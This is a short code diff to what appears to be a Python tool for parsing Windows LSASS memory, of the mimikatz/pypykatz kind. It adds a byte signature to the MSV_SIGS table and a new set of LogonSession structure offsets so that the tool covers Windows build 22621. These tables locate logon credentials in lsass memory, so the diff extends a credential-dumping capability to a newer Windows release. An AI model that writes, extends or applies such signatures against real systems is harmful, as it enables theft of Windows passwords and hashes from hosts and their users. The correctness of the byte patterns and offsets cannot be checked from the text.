@@ -181,6 +181,7 @@ MSV_SIGS = [
     (b'\x33\xff\x41\x89\x37\x4c\x8b\xf3\x45\x85\xc9\x74', 23, -4, 0, 17134),
     (b'\x33\xff\x45\x89\x37\x48\x8b\xf3\x45\x85\xc9\x74', 23, -4, 0, 15063),
     (b'\x33\xff\x41\x89\x37\x4c\x8b\xf3\x45\x85\xc0\x74', 16, -4, 0, 10240),
+    (b'\x45\x89\x37\x4c\x8b\xf7\x8b\xf3\x45\x85\xc0\x0f', 27, -4, 0, 22621),
 ]
 
 LSA_SIGS = [
@@ -198,6 +199,7 @@ LSA_SIGS = [
 # ── LogonSession offsets by build ───────────────────────────────
 
 def session_offsets(build):
+    if build >= 22621:  return (0x60, 0x90, 0xA0, 0xD8, 0x108)
     if build >= 22000:  return (0x70, 0xA0, 0xB0, 0xE8, 0x118)
     if build >= 9600:   return (0x70, 0x90, 0xA0, 0xD0, 0x108)
     if build >= 7601:   return (0x58, 0x78, 0x88, 0xBC, 0xF0)
